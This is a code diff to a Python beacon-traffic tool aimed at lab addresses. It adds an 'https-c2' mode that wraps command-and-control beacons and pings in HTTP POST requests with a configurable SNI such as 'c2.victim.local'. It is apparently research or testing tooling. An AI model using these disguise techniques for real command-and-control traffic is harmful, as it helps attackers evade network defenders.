@@ -61,6 +61,20 @@ def _tls_context():
     return ctx
 
 
+def _c2_port(args):
+    return int(getattr(args, 'port', None) or 9443)
+
+
+def _c2_sni(args):
+    return getattr(args, 'sni', None) or getattr(args, 'target', 'c2.victim.local')
+
+
+def _https_beacon_frame(body, sni):
+    return (b'POST /v1/beacon HTTP/1.1\r\nHost: ' + sni.encode()
+            + b'\r\nContent-Type: application/json\r\nContent-Length: '
+            + str(len(body)).encode() + b'\r\nConnection: keep-alive\r\n\r\n' + body)
+
+
 def _sample(rng, ranges):
     th = {}
     for k, (lo, hi) in ranges.items():
@@ -107,8 +121,8 @@ def run_window(theta, seconds, args, seed_offset):
         except (OSError, AttributeError):
             with lock:
                 counters["errors"] += 1
-        raw.connect((args.target, 9443))
-        return ctx.wrap_socket(raw, server_hostname=args.target)
+        raw.connect((args.target, _c2_port(args)))
+        return ctx.wrap_socket(raw, server_hostname=_c2_sni(args))
 
     def beacon():
         with lock:
@@ -117,7 +131,8 @@ def run_window(theta, seconds, args, seed_offset):
         payload = {"cmd": "beacon", "seq": seq}
         if pad > 0:
             payload["pad"] = "x" * pad
-        data = (json.dumps(payload) + "\n").encode()
+        raw_data = (json.dumps(payload) + "\n").encode()
+        data = _https_beacon_frame(raw_data, _c2_sni(args)) if getattr(args, 'transport', 'raw-tls') == 'https-c2' else raw_data
         ssock = connect_tls()
         try:
             with lock:
@@ -134,7 +149,10 @@ def run_window(theta, seconds, args, seed_offset):
                 if not chunk:
                     break
                 received += chunk
-            ok_count = received.count(b'"ok"')
+            if getattr(args, 'transport', 'raw-tls') == 'https-c2':
+                ok_count = 1 if b" 200 " in received.split(b"\r\n", 1)[0] else 0
+            else:
+                ok_count = sum(1 for tok in received.replace(b'"ok"', b'ok').split() if tok == b'ok')
             with lock:
                 counters["delivered"] += int(ok_count)
             return ok_count > 0
@@ -149,7 +167,10 @@ def run_window(theta, seconds, args, seed_offset):
         try:
             with lock:
                 counters["dummy_sent"] += 1
-            ssock.sendall(b'{"cmd":"ping"}\n')
+            if getattr(args, 'transport', 'raw-tls') == 'https-c2':
+                ssock.sendall(_https_beacon_frame(b'{"cmd":"ping"}\n', _c2_sni(args)))
+            else:
+                ssock.sendall(b'{"cmd":"ping"}\n')
             ssock.settimeout(0.5)
             try:
                 ssock.recv(4096)
@@ -206,6 +227,9 @@ def build_parser():
     p.add_argument("--probe-duration", type=float, default=2.0)
     p.add_argument("--candidates", type=int, default=5)
     p.add_argument("--target", default="10.10.2.2")
+    p.add_argument("--port", type=int, default=9443)
+    p.add_argument("--transport", choices=["raw-tls", "https-c2"], default="raw-tls")
+    p.add_argument("--sni", default="c2.victim.local")
     p.add_argument("--source-ip", default="10.10.1.2")
     p.add_argument("--seed", type=int, default=42)
     p.add_argument("--count", type=int, default=4)
